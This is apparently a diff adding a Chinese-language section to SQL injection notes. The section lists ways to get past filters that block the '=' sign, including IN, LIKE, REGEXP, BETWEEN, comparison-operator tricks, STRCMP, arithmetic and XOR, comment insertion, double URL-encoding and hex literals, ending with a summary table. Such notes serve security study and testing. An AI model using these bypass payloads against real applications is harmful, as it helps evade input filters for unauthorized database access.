@@ -348,6 +348,295 @@ SELECT * FROM users WHERE id = 1 * IF(1=1, 1, 0);
 
 
 
+### 集合与成员匹配：`IN` 运算符
+`IN` 是绕过 `=` 过滤最直观、兼容性也最好的一种写法，几乎通用于 MySQL、PostgreSQL、SQL Server、Oracle 和 SQLite。
+
+例：
+```
+-- 原始写法
+SELECT * FROM users WHERE username = 'admin' AND id = 1;
+
+-- 绕过写法
+SELECT * FROM users WHERE username IN ('admin') AND id IN (1);
+```
+
+- **特点**：语法简洁，不依赖特定数据库函数，既支持数值也支持字符串。
+    
+- **边界情况**：与 `=` 一样，`IN` 对 `NULL` 的比较结果仍是 `UNKNOWN`（不会匹配 `NULL` 行）。
+
+
+
+
+
+### 模式匹配与正则表达式
+
+
+#### ==1. `LIKE` / `ILIKE`==
+
+在不包含通配符（`%` 和 `_`）时，`LIKE` 在绝大多数情况下等价于精确匹配：
+
+例：
+```
+SELECT * FROM users WHERE username LIKE 'admin';
+```
+
+- **注意通配符陷阱**：如果待匹配值本身包含 `%` 或 `_`，会被解释为通配符导致误匹配，需要转义。
+    
+- **大小写与方言差异**：PostgreSQL 的 `LIKE` 默认区分大小写（不区分大小写需用 `ILIKE`）；MySQL 则取决于字段的排序规则（collation）；SQLite 的 `LIKE` 默认对 ASCII 字符不区分大小写。
+    
+- **尾随空格差异**：在部分 MySQL `PAD SPACE` 排序规则下，`'a' = 'a '` 判定为真，但 `LIKE` 逐字符比较，`'a' LIKE 'a '` 通常判定为假。
+
+
+
+例：
+![](20261221_174313.jpg)
+
+
+
+
+
+#### ==2. 正则表达式（`REGEXP` / `RLIKE` / `~` / `REGEXP_LIKE`）==
+
+利用正则表达式配合首尾锚点 `^` 和 `$`，可以实现严格的精确匹配：
+
+例：
+```
+-- MySQL
+SELECT * FROM users WHERE username REGEXP '^admin$';
+-- 或使用等价关键字 RLIKE
+SELECT * FROM users WHERE username RLIKE '^admin$';
+
+-- Oracle / MySQL 8.0+ / PostgreSQL
+SELECT * FROM users WHERE REGEXP_LIKE(username, '^admin$');
+
+-- PostgreSQL 运算符写法
+SELECT * FROM users WHERE username ~ '^admin$';
+```
+
+
+- **要点**：必须加 `^` 和 `$` 锚点，否则 `REGEXP 'admin'` 会做子串匹配（例如同时命中 `'administrator'`）；若值内含 `.`、`+`、`?` 等正则元字符，也需转义。
+
+
+例：
+```
+
+```
+
+
+
+
+
+
+
+
+
+
+
+### 比较运算符组合
+
+即使拦截了 `=`，如果放行了大于号（`>`）、小于号（`<`）或 `BETWEEN`，同样可以构造精确相等。
+
+
+
+#### 1. `BETWEEN ... AND ...`
+
+`BETWEEN` 表示闭区间，当上下界相同时就等价于 `=`：
+
+例：
+```
+SELECT * FROM users WHERE id BETWEEN 1 AND 1;
+SELECT * FROM users WHERE username BETWEEN 'admin' AND 'admin';
+```
+
+
+
+
+#### 2. 大于号与小于号组合
+
+- **离散整数场景**（利用相邻整数夹逼）：
+
+例：
+```
+SELECT * FROM users WHERE id > 0 AND id < 2;
+```
+
+
+**通用写法**（既不小于也不大于，适用于字符串、浮点数和整数）：
+
+例：
+```
+SELECT * FROM users WHERE NOT (username > 'admin') AND NOT (username < 'admin');
+-- 也可合并写为
+SELECT * FROM users WHERE NOT (username > 'admin' OR username < 'admin');
+```
+
+如果 `username` 为 `NULL`，比较结果为 `UNKNOWN`，`NOT UNKNOWN` 依然为 `UNKNOWN`，不会误匹配 `NULL` 行。
+
+
+
+
+
+#### 3. 不等号取反（仅限 `<>`）
+
+- 如果规则是**单字符级过滤**（拦截任何包含 `=` 的输入），那么 `!=`、`<=`、`>=` 以及 MySQL 的空值安全等于 `<=>` 会一并被拦截。
+    
+- 此时不含 `=` 的标准不等号 `<>` 配合取反依然有效：
+
+例：
+```
+SELECT * FROM users WHERE NOT (username <> 'admin');
+```
+
+
+
+
+
+### 字符串比较函数
+在布尔盲注或基于函数校验的场景中，字符串比较函数可以完全替代 `=`：
+
+
+#### 1. `STRCMP()`（MySQL）
+
+`STRCMP(str1, str2)` 在两字符串相等时返回 `0`，前者小返回 `-1`，前者大返回 `1`：
+
+例：
+```
+-- 相等时 STRCMP 返回 0，取反后为 TRUE (1)
+SELECT * FROM users WHERE NOT STRCMP(username, 'admin');
+
+-- 或者配合 IN
+SELECT * FROM users WHERE STRCMP(username, 'admin') IN (0);
+```
+
+
+
+#### 2. 查找函数 + 长度判断（通用思路）
+
+像 `INSTR()`、`LOCATE()`、`POSITION()`（或 SQL Server 的 `CHARINDEX()`）本身只判断子串是否存在，但结合长度相等（`LENGTH` / `CHAR_LENGTH`）即可实现精确匹配：
+
+例：
+```
+-- MySQL：确认位置非 0 且长度严格等于 5
+SELECT * FROM users WHERE INSTR(username, 'admin') AND LENGTH(username) IN (5);
+```
+
+_(注：若在区分大小写或存在多字节字符的场景下，需留意 `BINARY` 与 `CHAR_LENGTH` / `LENGTH` 的字节数差异。)_
+
+
+
+
+
+### 算术与位运算（主要用于 MySQL 数值判断）
+
+在支持隐式数值布尔转换的数据库（如 MySQL、SQLite）中，可以用结果是否为 `0` 来判断相等：
+
+例：
+```
+-- 减法判断：仅当 id 为 1 时结果为 0，NOT 0 为 TRUE
+SELECT * FROM users WHERE NOT (id - 1);
+
+-- 按位异或判断（MySQL）：相同数值异或结果为 0，NOT 0 为 TRUE
+SELECT * FROM users WHERE NOT (id ^ 1);
+```
+
+
+- **两个关键局限**：
+    
+    1. **方言不兼容**：PostgreSQL 要求 `NOT` 作用于布尔类型，直接写 `NOT (id - 1)` 会报错；且在 PostgreSQL 中 `^` 表示**幂运算**而非异或。
+        
+    2. **隐式转换风险**：在 MySQL 中非数字字符串（如 `'abc'`）参与减法时会被隐式转为 `0`，用 `NOT (col - 0)` 会造成误匹配，因此这类写法主要针对数值字段。
+
+
+
+
+
+
+### 解析层与规则层绕过（当过滤不是“全删 `=`”时）
+
+实际防护中，有时过滤并非无条件拦截字符 `=`，而是基于脆弱的正则或解码时序缺陷，这会导致“不换语法也能过”：
+
+例：
+```
+SELECT * FROM users WHERE id/**/=/**/1;
+SELECT * FROM users WHERE (id)=(1);
+```
+
+- **编解码顺序错位**：若过滤层在 URL 解码前检查输入（或仅做一次解码而后端做二次解码），`%3D` 或 `%253D` 可能绕过检查并最终被解析为 `=`。
+    
+- **组合绕过技巧**：实战中过滤往往不止限制 `=`，常伴随单引号过滤。此时常将 `IN` 与十六进制或 `CHAR()` 函数组合使用（如 MySQL 中 `username IN (0x61646d696e)`）。
+
+
+
+
+
+|**绕过类别**|**典型写法**|**适用类型**|**常见限制 / 注意点**|
+|---|---|---|---|
+|集合成员|`col IN ('admin')`|数值 / 字符串|兼容性最好，推荐最先了解|
+|模糊匹配|`col LIKE 'admin'`|字符串|需防 `%`/`_` 通配符；注意大小写与尾随空格|
+|正则匹配|`col REGEXP '^admin$'`|字符串|必须加 `^`、`$` 锚点；需转义正则元字符|
+|闭区间|`col BETWEEN 1 AND 1`|数值 / 字符串|依赖排序规则（collation）|
+|大小于组合|`NOT (col > x OR col < x)`|数值 / 字符串|若同时封禁 `>` 与 `<` 则失效|
+|不等取反|`NOT (col <> x)`|数值 / 字符串|需放行 `<>`；`!=` 含 `=` 会被拦|
+|比较函数|`NOT STRCMP(col, 'admin')`|字符串|主要用于 MySQL|
+|算术/位运算|`NOT (id - 1)` / `NOT (id ^ 1)`|数值|强依赖方言，PostgreSQL 不适用|
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
